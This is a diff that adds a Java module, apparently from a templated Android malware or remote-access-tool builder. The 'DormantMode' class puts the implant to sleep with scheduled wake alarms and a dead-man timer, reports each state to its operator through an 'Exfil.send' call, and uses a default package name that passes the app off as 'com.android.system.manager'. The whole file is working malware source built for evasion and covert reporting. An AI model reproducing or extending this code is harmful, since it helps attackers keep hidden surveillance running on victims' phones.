@@ -1,0 +1,122 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.app.AlarmManager;
+import android.app.PendingIntent;
+import android.content.Context;
+import android.content.Intent;
+import android.content.SharedPreferences;
+import android.os.Build;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+public class DormantMode {
+    private static final String PREFS = "dormant_cfg";
+    private static final String KEY_DORMANT = "is_dormant";
+    private static final String KEY_WAKE_AT = "wake_at";
+    private static final String KEY_DEADMAN = "deadman_at";
+    private static final String ACTION_WAKE_CHECK = "{{ config.android.package | default('com.android.system.manager') }}.DORMANT_WAKE";
+
+    private static final long DEADMAN_DEFAULT = 7L * 24 * 60 * 60 * 1000;
+
+    public static boolean isDormant(Context ctx) {
+        SharedPreferences sp = ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
+        if (!sp.getBoolean(KEY_DORMANT, false)) return false;
+
+        long wakeAt = sp.getLong(KEY_WAKE_AT, 0);
+        long deadman = sp.getLong(KEY_DEADMAN, 0);
+        long now = System.currentTimeMillis();
+
+        if ((wakeAt > 0 && now >= wakeAt) || (deadman > 0 && now >= deadman)) {
+            wake(ctx);
+            return false;
+        }
+        return true;
+    }
+
+    public static void sleep(Context ctx, long durationMs) {
+        long now = System.currentTimeMillis();
+        long wakeAt = now + durationMs;
+        long deadman = now + Math.max(durationMs * 2, DEADMAN_DEFAULT);
+
+        SharedPreferences sp = ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
+        sp.edit()
+            .putBoolean(KEY_DORMANT, true)
+            .putLong(KEY_WAKE_AT, wakeAt)
+            .putLong(KEY_DEADMAN, deadman)
+            .apply();
+
+        scheduleWakeCheck(ctx, wakeAt);
+
+        Exfil.send("DORMANT", "sleeping:" + durationMs + "ms wake_at:" + wakeAt);
+    }
+
+    public static void sleepUntil(Context ctx, long timestamp) {
+        long now = System.currentTimeMillis();
+        long deadman = Math.max(timestamp + DEADMAN_DEFAULT, now + DEADMAN_DEFAULT);
+
+        SharedPreferences sp = ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
+        sp.edit()
+            .putBoolean(KEY_DORMANT, true)
+            .putLong(KEY_WAKE_AT, timestamp)
+            .putLong(KEY_DEADMAN, deadman)
+            .apply();
+
+        scheduleWakeCheck(ctx, timestamp);
+
+        Exfil.send("DORMANT", "sleeping_until:" + timestamp);
+    }
+
+    public static void wake(Context ctx) {
+        ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE).edit()
+            .putBoolean(KEY_DORMANT, false)
+            .remove(KEY_WAKE_AT)
+            .remove(KEY_DEADMAN)
+            .apply();
+
+        cancelWakeCheck(ctx);
+
+        Exfil.send("DORMANT", "awake");
+    }
+
+    public static String status(Context ctx) {
+        SharedPreferences sp = ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
+        boolean dormant = sp.getBoolean(KEY_DORMANT, false);
+        long wakeAt = sp.getLong(KEY_WAKE_AT, 0);
+        long deadman = sp.getLong(KEY_DEADMAN, 0);
+        long now = System.currentTimeMillis();
+        StringBuilder sb = new StringBuilder();
+        sb.append("dormant=").append(dormant);
+        if (dormant && wakeAt > 0) {
+            sb.append(" wake_in=").append((wakeAt - now) / 1000).append("s");
+        }
+        if (dormant && deadman > 0) {
+            sb.append(" deadman_in=").append((deadman - now) / 1000).append("s");
+        }
+        return sb.toString();
+    }
+
+    private static void scheduleWakeCheck(Context ctx, long triggerAt) {
+        AlarmManager am = (AlarmManager) ctx.getSystemService(Context.ALARM_SERVICE);
+        if (am == null) return;
+        PendingIntent pi = makePI(ctx);
+        try {
+            am.setRepeating(AlarmManager.RTC_WAKEUP, triggerAt,
+                AlarmManager.INTERVAL_HALF_DAY, pi);
+        } catch (Exception ignored) {
+            am.set(AlarmManager.RTC_WAKEUP, triggerAt, pi);
+        }
+    }
+
+    private static void cancelWakeCheck(Context ctx) {
+        AlarmManager am = (AlarmManager) ctx.getSystemService(Context.ALARM_SERVICE);
+        if (am == null) return;
+        am.cancel(makePI(ctx));
+    }
+
+    private static PendingIntent makePI(Context ctx) {
+        Intent i = new Intent(ACTION_WAKE_CHECK);
+        i.setPackage(ctx.getPackageName());
+        return PendingIntent.getBroadcast(ctx, 7799, i,
+            PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_IMMUTABLE);
+    }
+}
